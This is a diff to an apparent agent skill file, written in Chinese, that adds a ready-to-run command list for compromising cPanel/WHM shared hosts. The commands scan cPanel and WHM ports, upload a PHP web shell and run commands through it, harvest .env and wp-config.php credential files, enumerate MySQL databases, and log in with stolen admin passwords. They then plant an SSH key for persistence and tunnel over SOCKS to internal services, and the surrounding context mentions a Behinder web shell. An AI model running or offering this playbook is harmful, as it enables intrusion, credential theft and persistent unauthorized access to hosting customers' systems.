@@ -26,6 +26,42 @@ description: "Use when a cPanel/WHM shared host: upload RCE → account radius �
 7. 持久化: 冰蝎马（AES-128-CBC）同点投递
 8. SSH 发现 → 写公钥 → `ssh -N -D` SOCKS（**jailshell 只禁交互 shell，端口转发不受影响**）→ 打外网不可见服务（WHM 2086 / cPanel 2077/2079 / Go 高端口 / Memcached）
 
+## 可直接复制跑的命令
+
+```bash
+# 1) 面识别（SSH 未必在 22，案中在 21098）
+nmap -Pn -p 2082,2083,2086,2087,2095,2096,21,22,21098 --open <ip>
+curl -sk -o /dev/null -w 'cpanel=%{http_code} -> %{redirect_url}\n' https://<ip>:2083/
+curl -sk -o /dev/null -w 'whm=%{http_code}\n' https://<ip>:2087/
+
+# 2) 上传面 + 目录列举（列举开 = 可打点信号）
+for h in $(cat hosts.txt); do
+  curl -sk -o /dev/null -w "$h uploads=%{http_code}\n" "https://$h/uploads/"
+done
+
+# 3) 上传（「响应 500 但文件先落盘」——以文件系统事实为准，不要被状态码骗）
+curl -sk -X POST "https://<host>/qr/logo" -F 'file=@p.php' -F 'id=1'
+curl -sk "https://<host>/uploads/p.php?cmd=id"
+
+# 4) 落地后读同账号全部站源码（在家目录内，别越 uid 边界）
+find /home/<user>/ -maxdepth 4 \( -name '.env' -o -name 'config.php' -o -name 'wp-config.php' \) 2>/dev/null
+
+# 5) 本账号全库枚举（127.0.0.1:3306，SHOW DATABASES 实测）
+mysql -h 127.0.0.1 -u <dbuser> -p'<dbpass>' -e 'SHOW DATABASES;'
+
+# 6) 明文管理员口令实测登录（302 -> /home 才算成立）
+curl -sk -i -X POST "https://<bizhost>/login" -d 'user=admin&pass=<plain>' | head -12
+
+# 7) SSH 端口发现（在 shell 内看监听，别只扫 top2000）
+ss -tlnp 2>/dev/null | grep -E ':(22|21098|[0-9]{4,5})\b'
+
+# 8) 写公钥 + SOCKS（jailshell 只禁交互 shell，端口转发照走）
+mkdir -p ~/.ssh && echo '<pubkey>' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys
+ssh -N -D 1080 -p <port> <user>@<ip>
+# proxychains4 -q curl -sk https://127.0.0.1:2087/     # WHM
+# proxychains4 -q nmap -Pn -sT -p 2077,2079,11211 127.0.0.1
+```
+
 ## 纪律与事故预防
 
 - `.user.ini` 缓存（5 分钟）→ 语法错误整站 500: `php -l` 先验 + base64 传源码再启用
